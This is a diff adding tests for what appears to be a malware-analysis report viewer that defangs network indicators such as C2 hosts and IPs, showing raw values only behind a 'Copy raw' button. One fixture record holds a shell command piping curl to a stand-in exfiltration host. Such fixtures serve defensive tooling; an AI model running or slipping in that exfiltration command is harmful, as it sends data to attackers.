@@ -272,3 +272,38 @@ test('view.css :host carries only alias tokens as var() and non-colour body rule
   assert.ok(hostBody.includes(bodyDecl), 'the body rule is mirrored on :host');
   assert.ok(/^:root:not\(\[data-theme\]\),:root\[data-theme=dark\]\{color-scheme:dark;--surface:#0f0e11/m.test(css), ':root blocks unchanged');
 });
+
+// ---- defanged network values ----
+const netRun = () => {
+  const mk = (sec, host) => ({ type: 'net', pid: 1, ts_ns: 1e9 + sec * 1e9, event: 'open', proto: 'tcp', dest: host, host, host_source: 'http' });
+  const recs = [...[1, 10, 20, 30].map((s) => mk(s, 'c2.example.net:8443')), mk(40, '198.51.100.7:80'),
+    { type: 'net', pid: 1, ts_ns: 1.5e9, event: 'dns', proto: null, dest: null, host: 'lookup.example.org', host_source: 'netd' },
+    { type: 'execve', pid: 1, ts_ns: 45e9, filename: '/system/bin/sh', argv: ['sh', '-c', 'curl http://exfil.example.com/up'] }];
+  return M.buildView({ records: recs, marksText: '', profile: { keys: {} }, templates: JSON.parse(data('templates.json')), pkg: 'com.example.sample' });
+};
+
+test('the raw form of a network value appears only in a Copy raw button', () => {
+  const h = M.renderView(netRun());
+  const rawAttrs = h.match(/data-copy="[^"]*"[^>]*>Copy raw</g) || [];
+  assert.equal(rawAttrs.length, 2);                                  // the C2 and the looked-up domain
+  const rest = h.replace(/<button[^>]*class="cp raw"[^>]*>Copy raw<\/button>/g, '');
+  for (const raw of ['c2.example.net', '198.51.100.7', 'lookup.example.org', 'exfil.example.com']) {
+    assert.ok(!rest.includes(raw), raw + ' leaked');
+    if (raw !== 'exfil.example.com' && raw !== '198.51.100.7') assert.ok(h.includes('data-copy="' + raw), raw + ' not copyable raw');
+  }
+  assert.ok(h.includes('data-copy="c2.example[.]net:8443">Copy</button>'));
+  assert.ok(h.includes('com.example.sample') && h.includes('href="https://attack.mitre.org/techniques/'));
+  assert.equal((M.renderView(V).match(/Copy raw/g) || []).length, 1);   // the fixture's C2 only
+});
+
+test('Copy raw copies the raw value through the same hook and goes back to its own label', async () => {
+  const { el, mk, click } = fakeEnv();
+  const got = [];
+  M.wireView(el, { copy: (t) => { got.push(t); return Promise.resolve(); } });
+  const c = mk('.cp', { attrs: { 'data-copy': '203.0.113.7' }, text: 'Copy raw' });
+  click(c);
+  await new Promise((r) => setImmediate(r));
+  assert.deepEqual(got, ['203.0.113.7']); assert.equal(c.textContent, 'Copied');
+  await new Promise((r) => setTimeout(r, 1700));
+  assert.equal(c.textContent, 'Copy raw');
+});
